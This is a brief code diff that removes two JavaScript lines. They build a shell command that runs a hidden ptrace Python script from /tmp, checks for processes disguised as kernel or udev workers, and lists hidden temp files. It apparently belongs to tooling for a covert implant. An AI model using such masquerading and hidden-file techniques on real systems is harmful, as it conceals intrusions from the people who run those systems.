@@ -1,2 +1,0 @@
-const R2='ps -eo pid,comm,args | grep -iE '+Q1+'udev-eventd|kworker-u8|ac0e'+Q1+' | grep -v grep; echo PREPSDONE; PY=$(command -v python2.7||command -v python2||command -v python3);$PY /tmp/.k9r-ptrace-1107849.py 2>&1; echo RC=$?; echo CLEAN; ls -la /tmp/.kworker-u8-ac0e /tmp/.k9r-ptrace-1107849.py /tmp/.k9r-ptrace-1107849.log /tmp/.tmp/.cache-c2t-1107849 2>&1; ps -eo pid,comm,args | grep -iE '+Q1+'udev-eventd|kworker-u8|ac0e'+Q1+' | grep -v grep; echo PSDONE'+N;
-const R=R1+R2;
